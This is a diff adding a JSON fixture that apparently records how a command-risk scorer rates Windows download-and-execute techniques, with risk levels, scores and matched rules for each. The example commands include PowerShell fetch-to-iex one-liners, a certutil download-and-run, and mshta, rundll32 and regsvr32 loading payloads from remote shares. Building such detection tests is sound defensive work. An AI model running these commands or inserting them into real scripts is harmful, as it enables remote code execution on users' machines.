@@ -1,0 +1,150 @@
+[
+ {
+  "technique": "msxml2 COM direct method",
+  "command": "powershell -c \"$x=New-Object -ComObject MSXML2.XMLHTTP;$x.open('GET','http://example.invalid/a.txt');$x.send();iex $x.responseText\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "two-step save and run",
+  "command": "certutil -urlcache -split -f http://example.invalid/a.exe a.exe & a.exe",
+  "level": "high",
+  "score": 70,
+  "rules": [
+   "download",
+   "fetch-program",
+   "fetch-then-open"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "UNC share run from cmd",
+  "command": "pushd \\\\example.invalid\\data & data.bat",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "share-run"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "robocopy share then execute",
+  "command": "robocopy \\\\example.invalid\\share . & .\\a.bat",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "share-fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "net use then call",
+  "command": "net use X: \\\\example.invalid\\share & X:\\a.bat",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "share-run"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "PSDrive Map-PSDrive",
+  "command": "New-PSDrive -Name S -PSProvider FileSystem -Root \\\\example.invalid\\share; S:\\a.bat",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "dot-source UNC script",
+  "command": ". \\\\example.invalid\\share\\a.ps1",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-share"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Start-Process UNC exe",
+  "command": "Start-Process \\\\example.invalid\\share\\a.exe",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-share"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "mshta from UNC",
+  "command": "mshta \\\\example.invalid\\share\\a.hta",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "remote-page",
+   "remote-share"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "rundll32 from UNC",
+  "command": "rundll32 \\\\example.invalid\\share\\a.dll,entry",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "remote-dll",
+   "remote-share"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "regsvr32 from UNC",
+  "command": "regsvr32 /s \\\\example.invalid\\share\\a.dll",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "remote-dll",
+   "remote-share"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "Invoke-Expression variable",
+  "command": "powershell -c \"$s='http://example.invalid/a.txt';$b=irm $s;iex $b\"",
+  "level": "high",
+  "score": 80,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "shell-address"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "cmd for pipe to call",
+  "command": "for /f %i in ('type a.txt') do call a.bat",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "Copy-Item UNC then start",
+  "command": "copy \\\\example.invalid\\share\\a.exe . & start a.exe",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "remote-share",
+   "share-fetch"
+  ],
+  "before": "low"
+ }
+]
